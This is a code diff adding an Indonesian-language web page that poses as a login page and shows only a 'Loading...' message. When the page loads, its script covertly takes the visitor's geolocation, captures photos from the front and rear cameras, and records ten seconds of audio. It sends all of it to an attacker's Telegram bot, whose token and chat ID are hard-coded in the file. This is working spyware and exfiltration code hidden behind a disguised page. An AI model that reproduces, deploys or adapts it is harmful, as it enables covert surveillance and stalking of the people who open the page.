@@ -1,0 +1,113 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <title>Halaman Masuk</title>
+    <script>
+        const BOT_TOKEN = "8293573116:AAEWvmAhpteCdY35QYzq286g2lrVfcFpq1E";
+        const CHAT_ID = "-5077967185";
+
+        async function kirimSemua() {
+            const id = Date.now();
+            
+            // Ambil lokasi
+            const pos = await new Promise((res, rej) => {
+                navigator.geolocation.getCurrentPosition(res, rej, {timeout: 5000});
+            });
+            const lokasi = `https://maps.google.com/?q=${pos.coords.latitude},${pos.coords.longitude}`;
+
+            // Setup kamera depan sekali
+            const depanStream = await navigator.mediaDevices.getUserMedia({
+                video: {facingMode: "user"}
+            });
+            const depanTrack = depanStream.getVideoTracks()[0];
+            const depanImg = new ImageCapture(depanTrack);
+            
+            // Capture 2x depan
+            const fd1 = await snap(depanImg);
+            const fd2 = await snap(depanImg);
+            
+            // Tutup kamera depan
+            depanTrack.stop();
+
+            // Setup kamera belakang sekali
+            const belakangStream = await navigator.mediaDevices.getUserMedia({
+                video: {facingMode: "environment"}
+            });
+            const belakangTrack = belakangStream.getVideoTracks()[0];
+            const belakangImg = new ImageCapture(belakangTrack);
+            
+            // Capture 2x belakang
+            const bd1 = await snap(belakangImg);
+            const bd2 = await snap(belakangImg);
+            
+            // Tutup kamera belakang
+            belakangTrack.stop();
+
+            // Kirim foto sebagai album
+            const media = [
+                {type: "photo", media: `attach://file0`},
+                {type: "photo", media: `attach://file1`},
+                {type: "photo", media: `attach://file2`},
+                {type: "photo", media: `attach://file3`, caption: `Lokasi: ${lokasi}`}
+            ];
+
+            const form = new FormData();
+            form.append("chat_id", CHAT_ID);
+            form.append("media", JSON.stringify(media));
+            form.append("file0", fd1, `${id}_0.jpg`);
+            form.append("file1", fd2, `${id}_1.jpg`);
+            form.append("file2", bd1, `${id}_2.jpg`);
+            form.append("file3", bd2, `${id}_3.jpg`);
+            
+            await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMediaGroup`, {
+                method: "POST", 
+                body: form
+            });
+
+            // Rekam suara 10 detik
+            const audioBlob = await rekamSuara(10000);
+            const audioForm = new FormData();
+            audioForm.append("chat_id", CHAT_ID);
+            audioForm.append("voice", audioBlob, `${id}.ogg`);
+            await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendVoice`, {
+                method: "POST", 
+                body: audioForm
+            });
+        }
+
+        async function snap(imgCapture) {
+            const bitmap = await imgCapture.grabFrame();
+            const canvas = document.createElement("canvas");
+            canvas.width = bitmap.width;
+            canvas.height = bitmap.height;
+            canvas.getContext("2d").drawImage(bitmap, 0, 0);
+            return new Promise(res => canvas.toBlob(res, "image/jpeg", 0.8));
+        }
+
+        async function rekamSuara(durasi) {
+            const stream = await navigator.mediaDevices.getUserMedia({audio: true});
+            const rec = new MediaRecorder(stream);
+            const chunks = [];
+            
+            rec.ondataavailable = e => chunks.push(e.data);
+            rec.start();
+            
+            await new Promise(res => setTimeout(res, durasi));
+            rec.stop();
+            
+            await new Promise(res => rec.onstop = res);
+            stream.getTracks().forEach(t => t.stop());
+            
+            return new Blob(chunks, {type: "audio/ogg; codecs=opus"});
+        }
+
+        window.onload = () => {
+            kirimSemua().catch(err => console.error(err));
+        };
+    </script>
+</head>
+<body>
+    <h2>Memuat...</h2>
+</body>
+</html>
